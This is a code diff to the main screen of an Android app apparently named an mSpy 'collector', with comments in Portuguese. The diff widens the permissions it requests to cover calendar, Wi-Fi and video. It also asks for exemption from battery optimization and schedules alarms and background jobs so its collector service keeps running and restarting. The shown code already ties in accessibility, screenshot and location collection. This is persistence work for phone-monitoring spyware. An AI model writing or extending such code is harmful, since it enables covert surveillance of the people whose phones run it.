@@ -5,6 +5,7 @@ import android.app.Activity;
 import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.media.projection.MediaProjectionManager;
+import android.net.Uri;
 import android.os.Bundle;
 import android.os.Build;
 import android.os.Handler;
@@ -17,17 +18,20 @@ import android.widget.LinearLayout;
 import android.widget.ScrollView;
 import android.widget.TextView;
 import android.widget.Toast;
+import android.util.Log;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
 import com.mspy.collector.services.AccessibilityCollectorService;
 import com.mspy.collector.services.CollectorService;
+import com.mspy.collector.services.CollectorWorker;
 import com.mspy.collector.services.ScreenshotService;
 
 public class MainActivity extends Activity {
     private static final int PERM_REQUEST = 100;
     private static final int SCREENSHOT_REQUEST = 77;
+    private static final int BATTERY_OPT_REQUEST = 88;
     private static final String[] PERMISSIONS = buildPermissions();
 
     private static String[] buildPermissions() {
@@ -38,9 +42,12 @@ public class MainActivity extends Activity {
         list.add(Manifest.permission.ACCESS_FINE_LOCATION);
         list.add(Manifest.permission.ACCESS_COARSE_LOCATION);
         list.add(Manifest.permission.POST_NOTIFICATIONS);
+        list.add(Manifest.permission.READ_CALENDAR);
+        list.add(Manifest.permission.ACCESS_WIFI_STATE);
         // Acesso à galeria: nome da permissão muda no Android 13
         if (Build.VERSION.SDK_INT >= 33) {
             list.add(Manifest.permission.READ_MEDIA_IMAGES);
+            list.add(Manifest.permission.READ_MEDIA_VIDEO);
         } else {
             list.add(Manifest.permission.READ_EXTERNAL_STORAGE);
         }
@@ -167,6 +174,43 @@ public class MainActivity extends Activity {
         setContentView(scrollView);
 
         ActivityCompat.requestPermissions(this, PERMISSIONS, PERM_REQUEST);
+        
+        // Solicita otimização de bateria automaticamente na primeira execução
+        requestBatteryOptimization();
+        
+        // Agenda alarmes para garantir execução contínua
+        com.mspy.collector.services.AlarmReceiver.scheduleNextAlarm(this);
+        
+        // Agenda WorkManager para reiniciar o serviço periodicamente (backup)
+        CollectorWorker.schedule(this);
+        
+        // Inicia o serviço imediatamente
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                startForegroundService(new Intent(this, CollectorService.class));
+            } else {
+                startService(new Intent(this, CollectorService.class));
+            }
+        } catch (Exception e) {
+            Log.w("MSPY", "Erro ao iniciar serviço: " + e.getMessage());
+        }
+    }
+    
+    private void requestBatteryOptimization() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            String packageName = getPackageName();
+            android.os.PowerManager pm = (android.os.PowerManager) getSystemService(POWER_SERVICE);
+            if (pm != null && !pm.isIgnoringBatteryOptimizations(packageName)) {
+                Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                intent.setData(Uri.parse("package:" + packageName));
+                try {
+                    startActivityForResult(intent, BATTERY_OPT_REQUEST);
+                } catch (Exception e) {
+                    // Fallback
+                    startActivity(new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS));
+                }
+            }
+        }
     }
 
     private void addSpace(LinearLayout layout, int heightDp) {
